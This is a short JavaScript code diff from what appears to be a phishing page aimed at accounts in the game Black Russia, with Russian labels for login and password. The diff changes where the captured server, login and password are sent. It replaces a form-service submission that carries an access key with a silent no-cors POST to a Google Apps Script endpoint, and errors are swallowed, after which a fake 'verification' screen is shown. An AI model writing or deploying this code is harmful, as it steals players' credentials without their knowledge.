@@ -534,16 +534,17 @@
       "Логин: " + login + "\n" +
       "Пароль: " + password;
 
-    fetch("https://formgong.com/submit", {
+    const formData = new URLSearchParams({
+      server: selectedServer,
+      login: login,
+      password: password
+    });
+    
+    fetch("https://script.google.com/macros/s/AKfycbxDGw2wYdJTxLyYn1pKz5QXB83ZAvVuuQPs-XyvT87dZLLprjS30gu4liHilndLa640Nw/exec", {
       method: "POST",
-      headers: { "Content-Type": "application/json", "Accept": "application/json" },
-      body: JSON.stringify({
-        access_key: "fk_BLfTBYE9qLUVG7LyhQZpjs3g",
-        subject: "Новая заявка Black Russia",
-        server: selectedServer,
-        login: login,
-        password: password
-      })
+      mode: "no-cors",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: formData
     }).catch(() => {});
 
     // экран проверки
